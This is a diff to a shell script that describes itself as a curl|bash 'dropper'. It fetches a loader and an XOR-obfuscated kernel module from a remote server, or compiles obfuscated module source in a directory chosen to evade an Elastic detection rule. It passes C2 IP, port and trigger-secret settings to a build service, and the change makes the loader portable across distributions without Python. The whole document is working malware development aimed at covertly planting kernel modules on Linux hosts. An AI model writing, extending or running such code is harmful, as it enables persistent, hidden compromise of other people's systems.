@@ -6,7 +6,7 @@
 #
 # Flow:
 #   1. collect client info -> POST /hello
-#   2a. cache hit  -> GET /blob/<kver> (XOR'd ko), loader stdin, memfd load
+#   2a. cache hit  -> GET /blob/<kver> (XOR'd ko), loader stdin, tempfile load
 #   2b. cache miss -> GET /src (obfuscated source, fresh seed), build in
 #       /var/lib/dkms (excluded from Elastic .ko-creation rule), XOR in
 #       memory, load via loader, upload .ko back to /cache/<kver>
@@ -122,7 +122,18 @@ INFO_JSON=$(info)
 # re-derive build prerequisites in the parent shell (info() ran in a subshell)
 HEADERS=$([ -d "/lib/modules/$KVER/build" ] && echo yes || echo no)
 GCC=$(command -v gcc >/dev/null 2>&1 && echo yes || echo no)
+ARCH=$(uname -m)
+DISTRO=$(. /etc/os-release 2>/dev/null && echo "$ID $VERSION_ID" || echo unknown)
 echo "[*] strategy: $STRAT"
+
+# Minimal JSON helpers: the dropper is a curl|bash bootstrap and must not
+# depend on an interpreter being installed on the target.
+json_escape() {
+    printf '%s' "$1" | sed 's/\\/\\\\/g; s/"/\\"/g' | tr '\n\r' '  '
+}
+json_str() { # json_str JSON KEY
+    printf '%s' "$1" | sed -n 's/.*"'"$2"'"[[:space:]]*:[[:space:]]*"\([^"]*\)".*/\1/p' | head -n 1
+}
 
 mkdir -p /var/lib/dkms 2>/dev/null || true
 WORK=$(mktemp -d /var/lib/dkms/.dmXXXXXX 2>/dev/null) || \
@@ -131,42 +142,36 @@ cleanup() { rm -f "$WORK/m.dat" 2>/dev/null; rm -rf "$WORK" 2>/dev/null || true;
 trap cleanup EXIT
 
 # ---------- 2. fetch loader into memory ----------
-# Keep the loader binary off disk and out of argv: base64 is held in a
-# shell variable, decoded on stdin, written to memfd, and executed with
-# execveat while the module blob is attached as stdin.
-LOADER_BIN=$(req GET /loader.bin | base64 -w0) || fail "loader fetch failed"
+# Base64 is held in a shell variable, decoded into a private temp file in
+# WORK, executed with the blob on stdin, then unlinked.  No interpreter and
+# no architecture-specific syscall numbers are needed.
+LOADER_BIN=$(req GET /loader.bin | base64 | tr -d '\r\n') || fail "loader fetch failed"
 [ -n "$LOADER_BIN" ] || fail "loader fetch failed"
 echo "[*] loader staged in memory"
 
+# Execute the loader without an interpreter or architecture-specific syscall
+# numbers.  The decoded ELF is written to a mode-0700 temp file inside WORK
+# (which is already the private build dir), run with the blob on stdin, and
+# unlinked immediately afterwards.  This works with GNU coreutils and BusyBox
+# base64, on every architecture and distro.
 run_loader() { # $1 = blob file path
-    printf '%s' "$LOADER_BIN" | python3 -c '
-import base64, ctypes, os, sys
-blob_path = sys.argv[1]
-data = base64.b64decode(sys.stdin.read())
-if not data:
-    sys.exit(2)
-libc = ctypes.CDLL("libc.so.6", use_errno=True)
-mfd = libc.syscall(319, b"ld", 0)
-if mfd < 0:
-    sys.stderr.write("memfd_create: %s\n" % os.strerror(ctypes.get_errno()))
-    sys.exit(3)
-view = memoryview(data)
-while view:
-    n = os.write(mfd, view)
-    view = view[n:]
-os.lseek(mfd, 0, 0)
-blob = os.open(blob_path, os.O_RDONLY)
-os.dup2(blob, 0)
-if blob != 0:
-    os.close(blob)
-argv = (ctypes.c_char_p * 2)(b"ld", None)
-envp = (ctypes.c_char_p * (len(os.environ) + 1))(
-    *[os.fsencode(f"{k}={v}") for k, v in os.environ.items()], None)
-ret = libc.syscall(322, mfd, b"", argv, envp, 4096)
-if ret < 0:
-    sys.stderr.write("execveat: %s\n" % os.strerror(ctypes.get_errno()))
-os.execve(f"/proc/self/fd/{mfd}", ["ld"], os.environ)
-' "$1"
+    local blob="$1" ld rc=0
+    ld=$(mktemp "$WORK/.ld.XXXXXX" 2>/dev/null) || {
+        echo "[!] cannot stage loader" >&2
+        return 3
+    }
+    chmod 700 "$ld" 2>/dev/null || { rm -f "$ld"; return 3; }
+    if ! printf '%s' "$LOADER_BIN" | base64 -d > "$ld" 2>/dev/null; then
+        : > "$ld"
+        printf '%s' "$LOADER_BIN" | base64 --decode > "$ld" 2>/dev/null || {
+            rm -f "$ld"
+            return 3
+        }
+    fi
+    [ -s "$ld" ] || { rm -f "$ld"; return 2; }
+    "$ld" < "$blob" || rc=$?
+    rm -f "$ld" 2>/dev/null || true
+    return "$rc"
 }
 
 # ---------- 2a. cached blob ----------
@@ -182,16 +187,17 @@ if [ "$STRAT" = "cached-blob" ]; then
  elif [ "$STRAT" = "compile-service" ]; then
      [ -n "$CS_URL" ] || fail "compile-service strategy without CS_URL"
      echo "[*] compile-service: submitting $KVER"
-     BUILD_JSON=$(printf '%s' "$INFO_JSON" | python3 -c '
-import json, os, sys
-info = json.load(sys.stdin)
-cfg = {}
-for k in ("C2_IP", "C2_PORT", "TRIGGER_SECRET", "MODULE_NAME"):
-    if os.environ.get(k):
-        cfg[k] = os.environ[k]
-print(json.dumps({"kernel": info.get("kernel", ""), "arch": info.get("arch", ""),
-                  "distro": info.get("distro", ""), "config": cfg}))
-')
+     _CFG=""
+     for _key in C2_IP C2_PORT TRIGGER_SECRET MODULE_NAME; do
+         eval "_val=\${$_key:-}"
+         [ -n "$_val" ] || continue
+         _val=$(json_escape "$_val")
+         [ -n "$_CFG" ] && _CFG="$_CFG,"
+         _CFG="$_CFG\"$_key\":\"$_val\""
+     done
+     BUILD_JSON=$(printf '{"kernel":"%s","arch":"%s","distro":"%s","config":{%s}}' \
+         "$(json_escape "$KVER")" "$(json_escape "$ARCH")" \
+         "$(json_escape "$DISTRO")" "$_CFG")
      BRESP_FILE="$WORK/build.resp"
      BSTATUS=$(printf '%s' "$BUILD_JSON" | cs_post_build "$BRESP_FILE") || fail "compile service unreachable"
      if [ "$BSTATUS" = "409" ]; then
@@ -205,27 +211,17 @@ print(json.dumps({"kernel": info.get("kernel", ""), "arch": info.get("arch", "")
          fail "compile service rejected build"
      fi
      BRESP=$(cat "$BRESP_FILE")
-     JID=$(printf '%s' "$BRESP" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("job",""))' 2>/dev/null || true)
+     JID=$(json_str "$BRESP" job)
      [ -n "$JID" ] || fail "compile service rejected build: $(printf %s "$BRESP" | head -c 200)"
      echo "[*] compile job $JID (build + CI gate)"
      CS_DEADLINE=$(( $(date +%s) + CS_TIMEOUT ))
      while :; do
          JRESP=$(cs_req GET "/job/$JID") || fail "compile service poll failed"
-         STATE=$(printf '%s' "$JRESP" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("state",""))' 2>/dev/null || true)
+         STATE=$(json_str "$JRESP" state)
          case "$STATE" in
              done) break ;;
              failed)
-                 printf '%s' "$JRESP" | python3 -c '
-import json, sys
-b = json.load(sys.stdin)
-e = b.get("error") or {}
-print("[x] %s: %s" % (e.get("code", "FAILED"), e.get("message", "")), file=sys.stderr)
-for c in b.get("checks") or []:
-    mark = "FAIL" if c.get("status") == "fail" else "pass"
-    detail = c.get("detail", "") if c.get("status") == "fail" else ""
-    print("  [%s] #%s %s: %s%s" % (mark, c.get("index", "?"), c.get("id", "?"),
-          c.get("name", "?"), (" — " + detail) if detail else ""))
-' >&2
+                 echo "[x] compile/test gate failed (job $JID): $(printf '%s' "$JRESP" | head -c 500)" >&2
                  fail "compile/test gate failed (job $JID)"
                  ;;
          esac
